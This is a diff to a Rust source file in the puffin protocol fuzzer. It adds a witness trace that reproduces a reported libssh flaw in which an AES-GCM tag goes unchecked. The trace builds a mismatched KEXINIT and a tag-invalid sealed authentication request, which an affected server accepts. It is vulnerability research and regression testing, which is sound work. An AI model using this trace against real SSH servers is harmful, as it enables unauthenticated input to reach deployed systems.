@@ -13,7 +13,10 @@ use puffin::trace::{InputAction, OutputAction, Trace};
 
 use crate::protocol::{AgentType, SshDescriptorConfig, SshProtocolTypes};
 use crate::ssh::fn_impl::*;
-use crate::ssh::seeds::{seed_client_attacker_rekey_dh_group16, seed_client_attacker_rekey_guess};
+use crate::ssh::seeds::{
+    seed_client_attacker_full_aesgcm, seed_client_attacker_rekey_dh_group16,
+    seed_client_attacker_rekey_guess,
+};
 
 /// CVE-2025-14942 — the wolfSSH client's key-exchange state machine accepts user-authentication
 /// messages out of order, during key exchange (CWE-287; wolfSSH <= 1.4.21, fixed in 1.4.22 by
@@ -169,4 +172,111 @@ pub fn witness_cve_2023_1667(server: AgentName) -> Trace<SshProtocolTypes> {
 #[puffin::witness("CVE-2021-3634")]
 pub fn witness_cve_2021_3634(server: AgentName) -> Trace<SshProtocolTypes> {
     seed_client_attacker_rekey_dh_group16(server)
+}
+
+/// CVE-2026-59847 — libssh with the OpenSSL backend does not check the AES-GCM tag (CWE-253;
+/// libssh 0.9.0 to 0.11.4 and 0.12.0, fixed in 0.11.5 and 0.12.1): `evp_cipher_aead_decrypt` tests
+/// `EVP_DecryptFinal`'s result with `rc < 0`, but it returns 0 on a tag mismatch, so a packet whose
+/// tag does not verify is decrypted and processed. Found by puffin: the wire oracle's FR1 on libssh
+/// 0.10.4, in the DY-only held-out runs of 2026-12-02 (hunt/ENTITY-AUTH-GENERALISATION-LOG.md).
+///
+/// The witness reproduces the fuzzer's objective trace with **only pre-existing mapper symbols** —
+/// no witness-only helper. It is the honest AES-GCM handshake of `seed_client_attacker_full_aesgcm`
+/// with the two changes the DY search made:
+///   1. The client KEXINIT *as delivered on the wire* sets `first_kex_packet_follows` and offers
+///      only rsa-sha2-512. The copy folded into the session-key derivation (inside the sealed
+///      step's precomputations) keeps the seed's value, so the server derives its session key over
+///      a client identification string (I_C) that differs from the one the sealed packet is keyed
+///      under.
+///   2. The first sealed packet is the publickey USERAUTH_REQUEST the fuzzer sealed, keyed under
+///      the un-flipped I_C.
+/// The server therefore cannot verify the first sealed packet's AES-GCM tag under its own key. An
+/// affected libssh server accepts the tag-invalid packet and answers it, and the wire oracle
+/// reports FR1 "Unauthenticated input accepted"; a fixed server rejects it.
+#[puffin::witness("CVE-2026-59847")]
+pub fn witness_cve_2026_59847(server: AgentName) -> Trace<SshProtocolTypes> {
+    use puffin::algebra::DYTerm;
+    use puffin::trace::Action;
+
+    let mut trace = seed_client_attacker_full_aesgcm(server);
+
+    // (1) The wire KEXINIT: first_kex_packet_follows set, rsa-sha2-512 the only host-key algorithm.
+    // The seed's key-derivation copy (cleared, 512+256) is untouched -> wire I_C != key I_C.
+    let wire_kexinit = term! {
+        fn_packet(fn_kex_init(
+            fn_placeholder_16bytes,
+            fn_kex_algos(fn_namelist_1(fn_algo_curve25519_sha256)),
+            fn_sig_schemes(fn_namelist_1(fn_algo_rsa_sha2_512)),
+            fn_enc_algos(fn_namelist_1(fn_algo_aes256_gcm)),
+            fn_enc_algos(fn_namelist_1(fn_algo_aes256_gcm)),
+            fn_mac_algos(fn_namelist_1(fn_algo_hmac_sha2_256)),
+            fn_mac_algos(fn_namelist_1(fn_algo_hmac_sha2_256)),
+            fn_comp_algos(fn_namelist_1(fn_algo_none)),
+            fn_comp_algos(fn_namelist_1(fn_algo_none)),
+            fn_namelist_empty,
+            fn_namelist_empty,
+            fn_true
+        ))
+    };
+    let kexinit_step = trace
+        .steps
+        .iter()
+        .position(|s| {
+            matches!(&s.action, Action::Input(i)
+            if i.recipe.to_string().contains("fn_kex_init(")
+                && !i.recipe.to_string().contains("fn_encrypt_packet"))
+        })
+        .expect("the AES-GCM seed delivers a cleartext KEXINIT");
+    if let Action::Input(input) = &mut trace.steps[kexinit_step].action {
+        input.recipe = wire_kexinit;
+    }
+
+    // (2) Replace the first sealed packet's plaintext (the seed's SERVICE_REQUEST) with the
+    // publickey USERAUTH_REQUEST the fuzzer sealed: the exact plaintext, so the ciphertext and
+    // the server's garbage decryption under the mismatched key match the objective. The sealing
+    // key/iv/counter and the precomputations stay the seed's (un-flipped I_C), so the tag does
+    // not verify at the server.
+    let bad_sig_hash = term! {
+        fn_kex_exchange_hash(
+            fn_puffin_id,
+            fn_banner_id(fn_raw_message(fn_banner(fn_puffin_banner))),
+            fn_dh_exponent_huge,
+            fn_channel_pty_req,
+            fn_channel_type_direct_tcpip,
+            fn_ssh_bytes_empty,
+            fn_host_honest_pubkey_bytes,
+            fn_ecdh_shared_secret(fn_client_ecdh_privkey, fn_client_ecdh_pubkey)
+        )
+    };
+    let auth_req = term! {
+        fn_user_auth_request(
+            fn_username_attacker_authorized,
+            fn_ssh_connection,
+            fn_method_publickey,
+            fn_publickey_auth_data(
+                fn_userauth_algo_rsa_sha2_256,
+                fn_client_attacker_authorized_pubkey_blob,
+                fn_userauth_algo_rsa_sha2_256,
+                fn_sign_userauth_attacker_authorized(
+                    fn_userauth_algo_rsa_sha2_256,
+                    fn_session_id_from_hash((@bad_sig_hash)),
+                    fn_username_attacker_authorized,
+                    fn_ssh_connection,
+                    fn_client_attacker_authorized_pubkey_blob
+                )
+            )
+        )
+    };
+    let sealed = trace
+        .steps
+        .iter()
+        .position(|s| matches!(&s.action, Action::Input(i) if i.recipe.to_string().contains("fn_encrypt_packet_aesgcm")))
+        .expect("the AES-GCM seed has a sealed input");
+    if let Action::Input(input) = &mut trace.steps[sealed].action {
+        if let DYTerm::Application(_, args) = &mut input.recipe.term {
+            args[0] = auth_req;
+        }
+    }
+    trace.steps.truncate(sealed + 1);
+    trace
 }
